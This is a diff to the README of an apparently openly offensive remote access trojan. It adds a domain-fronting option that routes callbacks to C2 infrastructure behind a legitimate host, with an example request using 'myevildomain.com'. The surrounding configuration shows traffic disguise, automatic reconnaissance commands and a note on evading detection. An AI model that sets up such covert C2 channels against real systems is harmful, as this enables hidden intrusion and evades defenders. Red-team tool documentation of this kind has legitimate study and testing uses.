@@ -13,12 +13,31 @@ Default profile configuration file `profile.json`:
                                 "X-AspNet-Version": "4.0.30319",
                                 "Set-Cookie": "ASP.NET_SessionId={{random}}[32];"
                 },
-
+        "domain-fronting": "off",
+        "domain-fronting-host": "google.ca",
         "autocommands": ["ipconfig", "route -nr", "netstat -ano", "ps"],
         "auto-interact": "on"
 }
 ```
 The `{{random}}[size]` syntax can be used to set arbitrary values at runtime.
+
+# Domain Fronting
+
+When the `domain-fronting` variable is set to `on`. The following `domain-fronting-host` value will be set to the host value you choose which should point to your C2 infrastructure. In this case `callback-url` should point to the website you are using for your domain fronting.
+
+Example:
+`domain-fronting-host` set to `myevildomain.com`
+`callback-url` set to `https://google.com`
+
+Will generate the following request to `https://google.com`:
+
+```
+GET /w4l3Mx8aW0 HTTP/1.1
+Host: myevildomain.com
+...
+```
+
+
 
 ## Advantage Against Detection
 The "core" RAT doesn't require a second stage to be injected / loaded in memory.
